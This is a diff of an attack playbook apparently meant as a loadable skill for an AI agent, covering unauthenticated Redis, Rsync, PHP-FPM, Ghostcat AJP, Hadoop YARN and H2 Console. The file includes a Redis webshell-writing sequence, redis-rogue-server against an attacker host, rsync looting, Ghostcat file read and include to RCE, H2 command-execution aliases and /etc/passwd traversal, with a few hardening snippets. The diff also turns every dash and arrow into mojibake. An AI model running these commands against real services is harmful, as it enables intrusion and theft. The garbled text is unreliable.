@@ -1,16 +1,17 @@
----
+﻿---
 name: unauthorized-access-common-services
+cwe: [CWE-287]
 description: >-
   Unauthorized access playbook for common exposed services. Use when Redis, Rsync, PHP-FPM, AJP/Ghostcat, Hadoop YARN, H2 Console, or similar management interfaces are exposed without authentication.
 ---
 
-# SKILL: Unauthorized Access to Common Services — Expert Attack Playbook
+# SKILL: Unauthorized Access to Common Services â€” Expert Attack Playbook
 
 > **AI LOAD INSTRUCTION**: Expert techniques for exploiting unauthenticated or weakly authenticated management services. Covers Redis write-to-RCE, Rsync data theft, PHP-FPM code execution, Ghostcat AJP file read, Hadoop YARN job submission, and H2 Console JNDI. These are infrastructure-level findings distinct from web application vulnerabilities.
 
 ## 0. RELATED ROUTING
 
-- [ssrf-server-side-request-forgery](../ssrf-server-side-request-forgery/SKILL.md) when these services are reachable via SSRF (e.g., SSRF → Redis)
+- [ssrf-server-side-request-forgery](../ssrf-server-side-request-forgery/SKILL.md) when these services are reachable via SSRF (e.g., SSRF â†’ Redis)
 - [jndi-injection](../jndi-injection/SKILL.md) when H2 Console or similar accepts JNDI connection strings
 - [deserialization-insecure](../deserialization-insecure/SKILL.md) when RMI Registry or T3 protocol is exposed
 - [network-protocol-attacks](../network-protocol-attacks/SKILL.md) for layer 2/3 attacks during service enumeration
@@ -25,24 +26,24 @@ Also load [PORT_SERVICE_MATRIX.md](./PORT_SERVICE_MATRIX.md) when you need:
 
 ---
 
-## 1. DISCOVERY — PORT SCANNING
+## 1. DISCOVERY â€” PORT SCANNING
 
 ```bash
 nmap -sV -p 6379,873,9000,8009,8088,8082,1099,9200,5984,2375,27017,11211 TARGET
 
 # Key ports:
-# 6379  — Redis
-# 873   — Rsync
-# 9000  — PHP-FPM (FastCGI)
-# 8009  — AJP (Tomcat Ghostcat)
-# 8088  — Hadoop YARN ResourceManager
-# 8082  — H2 Console (or embedded in Spring Boot)
-# 1099  — Java RMI Registry
-# 9200  — Elasticsearch
-# 5984  — CouchDB
-# 2375  — Docker API
-# 27017 — MongoDB
-# 11211 — Memcached
+# 6379  â€” Redis
+# 873   â€” Rsync
+# 9000  â€” PHP-FPM (FastCGI)
+# 8009  â€” AJP (Tomcat Ghostcat)
+# 8088  â€” Hadoop YARN ResourceManager
+# 8082  â€” H2 Console (or embedded in Spring Boot)
+# 1099  â€” Java RMI Registry
+# 9200  â€” Elasticsearch
+# 5984  â€” CouchDB
+# 2375  â€” Docker API
+# 27017 â€” MongoDB
+# 11211 â€” Memcached
 ```
 
 ---
@@ -102,7 +103,7 @@ Use `redis-rogue-server` to exploit master-slave replication for loading malicio
 
 ```bash
 python3 redis-rogue-server.py --rhost TARGET --lhost ATTACKER
-# Loads module via SLAVEOF → MODULE LOAD → system.exec
+# Loads module via SLAVEOF â†’ MODULE LOAD â†’ system.exec
 ```
 
 ### Hardening
@@ -129,7 +130,7 @@ rsync -av TARGET::MODULE_NAME /tmp/loot/
 # Download entire module contents
 ```
 
-### Exploitation — Write Crontab
+### Exploitation â€” Write Crontab
 
 ```bash
 # Create reverse shell cron:
@@ -190,7 +191,7 @@ python3 gopherus.py --exploit fastcgi
 ### Hardening
 
 ```ini
-; php-fpm.conf — bind to socket only:
+; php-fpm.conf â€” bind to socket only:
 listen = /var/run/php-fpm.sock
 ; If TCP required, restrict:
 listen.allowed_clients = 127.0.0.1
@@ -198,11 +199,11 @@ listen.allowed_clients = 127.0.0.1
 
 ---
 
-## 5. GHOSTCAT — AJP (PORT 8009) — CVE-2020-1938
+## 5. GHOSTCAT â€” AJP (PORT 8009) â€” CVE-2020-1938
 
 ### Mechanism
 
-Apache JServ Protocol (AJP) is used between reverse proxy and Tomcat. AJP trusts all incoming data — an attacker connecting directly can set `javax.servlet.include.request_uri` to read arbitrary files from the webapp directory.
+Apache JServ Protocol (AJP) is used between reverse proxy and Tomcat. AJP trusts all incoming data â€” an attacker connecting directly can set `javax.servlet.include.request_uri` to read arbitrary files from the webapp directory.
 
 ### File Read
 
@@ -211,12 +212,12 @@ Apache JServ Protocol (AJP) is used between reverse proxy and Tomcat. AJP trusts
 python3 ajpShooter.py TARGET 8009 /WEB-INF/web.xml read
 
 # Reads any file within the webapp root:
-# /WEB-INF/web.xml          — deployment descriptor
-# /WEB-INF/classes/*.class  — compiled Java classes
-# /WEB-INF/lib/*.jar        — library JARs
+# /WEB-INF/web.xml          â€” deployment descriptor
+# /WEB-INF/classes/*.class  â€” compiled Java classes
+# /WEB-INF/lib/*.jar        â€” library JARs
 ```
 
-### File Include → RCE
+### File Include â†’ RCE
 
 If a file upload exists (e.g., uploaded JSP disguised as image), AJP can include it as JSP:
 
@@ -228,7 +229,7 @@ python3 ajpShooter.py TARGET 8009 /uploaded_avatar.txt eval
 ### Hardening
 
 ```xml
-<!-- server.xml — disable AJP or add secret: -->
+<!-- server.xml â€” disable AJP or add secret: -->
 <Connector port="8009" protocol="AJP/1.3" secretRequired="true" secret="STRONG_SECRET"/>
 <!-- Or remove the AJP connector entirely -->
 ```
@@ -241,7 +242,7 @@ python3 ajpShooter.py TARGET 8009 /uploaded_avatar.txt eval
 
 ```bash
 curl http://TARGET:8088/cluster
-# If accessible → unauthenticated YARN ResourceManager UI
+# If accessible â†’ unauthenticated YARN ResourceManager UI
 ```
 
 ### RCE via Application Submission
@@ -312,25 +313,25 @@ CALL EXEC('id');
 ## 8. QUICK REFERENCE
 
 ```text
-# Redis — check auth:
+# Redis â€” check auth:
 redis-cli -h TARGET ping
 
-# Redis — write webshell:
+# Redis â€” write webshell:
 SET x "<?php system($_GET['c']);?>"
 CONFIG SET dir /var/www/html/
 CONFIG SET dbfilename shell.php
 SAVE
 
-# Rsync — list modules:
+# Rsync â€” list modules:
 rsync TARGET::
 
-# Ghostcat — read web.xml:
+# Ghostcat â€” read web.xml:
 python3 ajpShooter.py TARGET 8009 /WEB-INF/web.xml read
 
-# YARN — submit RCE job:
+# YARN â€” submit RCE job:
 curl -X POST http://TARGET:8088/ws/v1/cluster/apps/new-application
 
-# H2 — RCE via alias:
+# H2 â€” RCE via alias:
 CREATE ALIAS EXEC AS '...Runtime.exec...'; CALL EXEC('id');
 ```
 
@@ -345,7 +346,7 @@ CREATE ALIAS EXEC AS '...Runtime.exec...'; CALL EXEC('id');
 location /static {
     alias /var/www/static/;
 }
-# Access: /static../etc/passwd → resolves to /var/www/etc/passwd
+# Access: /static../etc/passwd â†’ resolves to /var/www/etc/passwd
 # The missing trailing slash on location causes path traversal
 
 # Fix: location /static/ (with trailing slash matching alias)
@@ -376,13 +377,13 @@ True-Client-IP: 127.0.0.1
 ```
 # Caddy with templates enabled:
 # If user input reaches Caddy template rendering:
-{{.Req.Host}}          → Information disclosure
-{{readFile "/etc/passwd"}}  → Local file read via Go template
+{{.Req.Host}}          â†’ Information disclosure
+{{readFile "/etc/passwd"}}  â†’ Local file read via Go template
 # This is essentially a Go template injection through proxy config
 ```
 
 ### Useful Tools
 
-- `yandex/gixy` — Nginx configuration analyzer
-- `Raelize/Kyubi` — Reverse proxy misconfiguration scanner
-- `GerbenJavado/bypass-url-parser` — URL parser confusion tester
+- `yandex/gixy` â€” Nginx configuration analyzer
+- `Raelize/Kyubi` â€” Reverse proxy misconfiguration scanner
+- `GerbenJavado/bypass-url-parser` â€” URL parser confusion tester
